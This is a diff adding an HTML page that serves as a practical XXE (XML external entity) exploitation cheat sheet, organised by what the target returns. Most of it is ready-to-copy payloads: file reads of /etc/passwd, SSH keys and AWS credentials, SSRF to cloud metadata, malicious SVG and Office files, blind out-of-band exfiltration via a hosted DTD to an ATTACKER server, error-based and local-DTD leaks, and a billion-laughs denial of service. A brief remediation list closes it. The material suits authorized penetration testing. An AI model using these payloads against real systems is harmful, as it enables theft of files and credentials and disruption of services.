@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>XML external entities — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">X<span>XE</span></div>
+  <span class="tag">XXE reference · by what comes back</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>XML external entities — Reference</h1>
+    <div class="sub">An entity is a name for a value. A value can be a file, or an address</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>XML external entity injection</strong>. It is organised by what the application shows you: the value itself, an error, or nothing at all. Use only on systems you are authorized to test. <code>ATTACKER</code> is a server you control.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Find where XML goes in: bodies with Content-Type xml, SOAP, RSS, SAML, sitemaps, and the files</span><span class="ln">   that are XML underneath (SVG, DOCX, XLSX, PPTX, ODT, GPX, plist).</span><span class="ln">2. Does a value you send come back in the answer?       -&gt; in-band</span><span class="ln">3. Declare an entity with a value of your own and use it. Expanded? The parser honours DOCTYPEs.</span><span class="ln">4. Make it external: file:///etc/passwd, then your own server.</span><span class="ln">5. Nothing comes back? Check for errors that quote your input, then for requests to your server.</span></code></pre>
+<pre><code><span class="ln">&lt;?xml version="1.0"?&gt;</span><span class="ln">&lt;!DOCTYPE r [&lt;!ENTITY probe "expanded-7x"&gt;]&gt;</span><span class="ln">&lt;r&gt;&lt;field&gt;&amp;probe;&lt;/field&gt;&lt;/r&gt;</span></code></pre>
+<h1 id="the-value-comes-back">The value comes back</h1>
+<h2 id="in-band">In-band: read a file</h2>
+<pre><code><span class="ln">&lt;?xml version="1.0"?&gt;</span><span class="ln">&lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM "file:///etc/passwd"&gt;]&gt;</span><span class="ln">&lt;invoice&gt;&lt;customer&gt;&amp;x;&lt;/customer&gt;&lt;/invoice&gt;</span></code></pre>
+<p>Put <code>&amp;x;</code> in every field in turn: only some are echoed. Files worth asking for:</p>
+<pre><code><span class="ln">/etc/passwd   /etc/hostname   /etc/hosts   /proc/self/environ   /proc/self/cmdline</span><span class="ln">the application's own configuration (database passwords, API keys)   ~/.ssh/id_rsa   ~/.aws/credentials</span></code></pre>
+<h2 id="ssrf">From XXE to SSRF</h2>
+<p>The address of an entity can be a URL. The server fetches it and pastes the answer in.</p>
+<pre><code><span class="ln">&lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM "http://127.0.0.1:8080/admin"&gt;]&gt;</span><span class="ln">&lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/"&gt;]&gt;</span></code></pre>
+<h2 id="files-that-are-not-xml">Files that are not XML</h2>
+<p>What an entity brings in is parsed as XML. Source code, HTML, binary files and anything with a stray <code>&lt;</code> or <code>&amp;</code> break the document.</p>
+<pre><code><span class="ln"><span class="c-cmt"># PHP: read the file through a filter that leaves only letters and digits</span></span><span class="ln">&lt;!ENTITY x SYSTEM "php://filter/convert.base64-encode/resource=/var/www/html/config.php"&gt;</span><span class="ln">&lt;!ENTITY x SYSTEM "php://filter/read=string.rot13/resource=index.php"&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Anywhere: wrap the file in CDATA with parameter entities, in a DTD you host</span></span><span class="ln">&lt;!ENTITY % start "&lt;![CDATA["&gt;</span><span class="ln">&lt;!ENTITY % file SYSTEM "file:///etc/fstab"&gt;</span><span class="ln">&lt;!ENTITY % end "]]&gt;"&gt;</span><span class="ln">&lt;!ENTITY % all "&lt;!ENTITY joined '%start;%file;%end;'&gt;"&gt;</span><span class="ln">%all;</span><span class="ln"><span class="c-cmt"># ...then in the document:  &lt;!DOCTYPE r SYSTEM "http://ATTACKER/wrap.dtd"&gt; &lt;r&gt;&amp;joined;&lt;/r&gt;</span></span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Java: a directory listing            &lt;!ENTITY x SYSTEM "file:///etc/"&gt;</span></span><span class="ln"><span class="c-cmt"># Java: files inside archives          jar:file:///tmp/a.zip!/inner.txt</span></span></code></pre>
+<h1 id="no-doctype-allowed">No DOCTYPE allowed</h1>
+<h2 id="xinclude">XInclude</h2>
+<p>When your input is only a fragment inside a document the server builds, you cannot declare entities. If the server processes XInclude, an element does the same job:</p>
+<pre><code><span class="ln">&lt;foo xmlns:xi="http://www.w3.org/2001/XInclude"&gt;</span><span class="ln">  &lt;xi:include parse="text" href="file:///etc/passwd"/&gt;</span><span class="ln">&lt;/foo&gt;</span></code></pre>
+<p><code>parse="text"</code> matters: without it the file would have to be XML.</p>
+<h2 id="content-type">A parser you were not told about</h2>
+<p>Many JSON endpoints still accept XML. Change the header and translate the body.</p>
+<pre><code><span class="ln">POST /api/quote                         POST /api/quote</span><span class="ln">Content-Type: application/json          Content-Type: application/xml</span><span class="ln blank">&nbsp;</span><span class="ln">{"client": "x", "pages": 10}            &lt;?xml version="1.0"?&gt;</span><span class="ln">                                        &lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM "file:///etc/passwd"&gt;]&gt;</span><span class="ln">                                        &lt;quote&gt;&lt;client&gt;&amp;x;&lt;/client&gt;&lt;pages&gt;10&lt;/pages&gt;&lt;/quote&gt;</span></code></pre>
+<p>Also try <code>text/xml</code>, and a form field sent as <code>application/x-www-form-urlencoded</code> whose value is XML.</p>
+<h2 id="files-with-xml-inside">Files with XML inside</h2>
+<pre><code><span class="ln"><span class="c-cmt"># SVG: an image that is an XML document</span></span><span class="ln">&lt;?xml version="1.0"?&gt;</span><span class="ln">&lt;!DOCTYPE svg [&lt;!ENTITY x SYSTEM "file:///etc/hostname"&gt;]&gt;</span><span class="ln">&lt;svg xmlns="http://www.w3.org/2000/svg" width="300" height="60"&gt;</span><span class="ln">  &lt;title&gt;&amp;x;&lt;/title&gt;</span><span class="ln">  &lt;text x="10" y="30"&gt;&amp;x;&lt;/text&gt;</span><span class="ln">&lt;/svg&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Office documents: a ZIP of XML files</span></span><span class="ln">unzip book.xlsx -d book &amp;&amp; cd book</span><span class="ln"><span class="c-cmt">#   xlsx: xl/sharedStrings.xml (cell text), xl/workbook.xml      docx: word/document.xml</span></span><span class="ln"><span class="c-cmt">#   any:  [Content_Types].xml, docProps/core.xml</span></span><span class="ln"><span class="c-cmt">#   add the DOCTYPE and use the entity in a value that the application shows</span></span><span class="ln">zip -r ../evil.xlsx .</span></code></pre>
+<h1 id="nothing-comes-back">Nothing comes back</h1>
+<h2 id="blind-out-of-band">Blind, out-of-band</h2>
+<p>First prove the parser fetches things for you:</p>
+<pre><code><span class="ln">&lt;!DOCTYPE r [&lt;!ENTITY % ping SYSTEM "http://ATTACKER/ping"&gt; %ping;]&gt;</span><span class="ln">&lt;r/&gt;</span></code></pre>
+<p>Then make it carry a file. The value of one entity has to end up inside the address of another, and that is only allowed in an <strong>external DTD</strong>. Host this as <code>evil.dtd</code>:</p>
+<pre><code><span class="ln">&lt;!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/hostname"&gt;</span><span class="ln">&lt;!ENTITY % wrap "&lt;!ENTITY &amp;#x25; send SYSTEM 'http://ATTACKER/x?d=%file;'&gt;"&gt;</span><span class="ln">%wrap;</span><span class="ln">%send;</span></code></pre>
+<p>and send a document that loads it:</p>
+<pre><code><span class="ln">&lt;?xml version="1.0"?&gt;</span><span class="ln">&lt;!DOCTYPE r [&lt;!ENTITY % ext SYSTEM "http://ATTACKER/evil.dtd"&gt; %ext;]&gt;</span><span class="ln">&lt;r/&gt;</span></code></pre>
+<blockquote>
+<p><code>&amp;#x25;</code> is a percent sign: the inner declaration must not be read as an entity reference until the outer one is expanded. Without a base64 filter, only files with a single line and no odd characters fit in a URL. FTP (<code>ftp://ATTACKER/%file;</code>) carries multi-line files on older Java.</p>
+</blockquote>
+<h2 id="blind-error-based">Blind, error-based</h2>
+<p>If parser errors are shown, a file can travel in an error message. Ask for a file that does not exist, with the secret as its name.</p>
+<pre><code><span class="ln"><span class="c-cmt"># With a DTD you host:</span></span><span class="ln">&lt;!ENTITY % file SYSTEM "file:///etc/hostname"&gt;</span><span class="ln">&lt;!ENTITY % wrap "&lt;!ENTITY &amp;#x25; fail SYSTEM 'file:///nowhere/%file;'&gt;"&gt;</span><span class="ln">%wrap;</span><span class="ln">%fail;</span><span class="ln"><span class="c-cmt"># -&gt; failed to load external entity "file:///nowhere/web-01"</span></span></code></pre>
+<p>No way out to your server? Use a DTD that is <strong>already on the target's disk</strong>. If it defines a parameter entity and then uses it at the top level, declare that entity yourself first: the first declaration wins, and your text is read as part of that file, where nesting is allowed.</p>
+<pre><code><span class="ln">&lt;?xml version="1.0"?&gt;</span><span class="ln">&lt;!DOCTYPE r [</span><span class="ln">  &lt;!ENTITY % local SYSTEM "file:///usr/share/app/schema.dtd"&gt;</span><span class="ln">  &lt;!ENTITY % the_one_it_uses '</span><span class="ln">    &lt;!ENTITY &amp;#x25; file SYSTEM "file:///etc/hostname"&gt;</span><span class="ln">    &lt;!ENTITY &amp;#x25; wrap "&lt;!ENTITY &amp;#x26;#x25; fail SYSTEM &amp;#x27;file:///nowhere/&amp;#x25;file;&amp;#x27;&gt;"&gt;</span><span class="ln">    &amp;#x25;wrap;</span><span class="ln">    &amp;#x25;fail;</span><span class="ln">  '&gt;</span><span class="ln">  %local;</span><span class="ln">]&gt;</span><span class="ln">&lt;r/&gt;</span></code></pre>
+<p>DTDs that are often there:</p>
+<pre><code><span class="ln">/usr/share/yelp/dtd/docbookx.dtd              entity ISOamso          (GNOME desktops)</span><span class="ln">/usr/share/xml/fontconfig/fonts.dtd           entity constant</span><span class="ln">/usr/share/xml/scrollkeeper/dtds/scrollkeeper-omf.dtd        entity url.attribute.set</span><span class="ln">C:\Windows\System32\wbem\xml\cim20.dtd        entity SuperClass</span></code></pre>
+<h1 id="denial-of-service">Denial of service</h1>
+<p>Worth knowing, not worth firing at a production system.</p>
+<pre><code><span class="ln">&lt;!DOCTYPE r [&lt;!ENTITY a "aaaaaaaaaa"&gt;&lt;!ENTITY b "&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;"&gt;&lt;!ENTITY c "&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;"&gt;]&gt;</span><span class="ln">&lt;r&gt;&amp;c;&lt;/r&gt;            (billion laughs: each level multiplies by ten)</span></code></pre>
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li>Turn off DTDs altogether if you can. Otherwise turn off external entities and external DTD</li>
+</ul>
+<p>loading in the parser, and do not expand entities into the document.</p>
+<ul>
+<li>PHP: do not pass <code>LIBXML_NOENT</code> or <code>LIBXML_DTDLOAD</code>. Java: <code>disallow-doctype-decl</code>. .NET:</li>
+</ul>
+<p><code>DtdProcessing.Prohibit</code>. Python: <code>defusedxml</code>.</p>
+<ul>
+<li>Do not call XInclude on documents that contain user input.</li>
+<li>Treat SVG and Office uploads as XML from an untrusted source.</li>
+<li>Accept one content type per endpoint and reject the rest.</li>
+<li>Do not show parser errors to users.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
